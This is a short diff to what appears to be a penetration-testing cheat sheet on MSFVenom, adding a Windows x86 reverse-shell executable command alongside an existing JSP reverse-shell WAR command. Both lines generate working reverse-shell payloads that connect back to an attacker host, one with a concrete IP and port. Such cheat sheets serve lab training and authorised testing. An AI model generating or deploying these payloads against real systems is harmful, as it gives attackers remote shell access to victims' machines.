@@ -16,7 +16,7 @@ Web:
 * WAR: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=Your_IP_Address LPORT=Your_Port_to_Connect_On  -f war > shell.war`
 
 Windows binary:
-* ...
+* Windows x86: `msfvenom -p windows/shell_reverse_tcp LHOST=10.11.0.130 LPORT=5678 EXITFUNC=thread -f exe -a x86 --platform windows -o revShell-winx86_p5678.exe`
 
 ## Other MSFVenom options?
 There’s plenty of other options to sink your teeth into, but they’re out of the scope for this article — Here’s a little list of the most common you’ll probably use that haven’t been covered already:
